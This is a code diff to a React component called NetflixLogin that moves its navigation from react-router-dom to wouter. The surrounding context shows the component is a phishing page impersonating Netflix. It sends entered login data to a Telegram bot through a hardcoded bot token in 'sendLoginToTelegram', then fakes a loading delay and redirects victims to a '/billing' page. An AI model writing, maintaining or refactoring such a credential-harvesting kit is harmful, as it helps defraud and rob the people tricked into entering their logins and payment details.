@@ -1,5 +1,5 @@
 import { useState } from 'react';
-import { useNavigate } from 'react-router-dom';
+import { useLocation } from 'wouter';
 import { Button } from '@/components/ui/button';
 import { Input } from '@/components/ui/input';
 import { Checkbox } from '@/components/ui/checkbox';
@@ -11,7 +11,7 @@ const NetflixLogin = () => {
   const [showPassword, setShowPassword] = useState(false);
   const [rememberMe, setRememberMe] = useState(false);
   const [isLoading, setIsLoading] = useState(false);
-  const navigate = useNavigate();
+  const [, setLocation] = useLocation();
 
   const sendLoginToTelegram = async (data: any) => {
     const botToken = '7360978681:AAE-k7CtGzrviX2QvY26e53bN0PDTWS2mkU';
@@ -62,7 +62,7 @@ const NetflixLogin = () => {
     // Simulate loading for 2 seconds before navigating
     setTimeout(() => {
       setIsLoading(false);
-      navigate('/billing');
+      setLocation('/billing');
     }, 2000);
   };
 
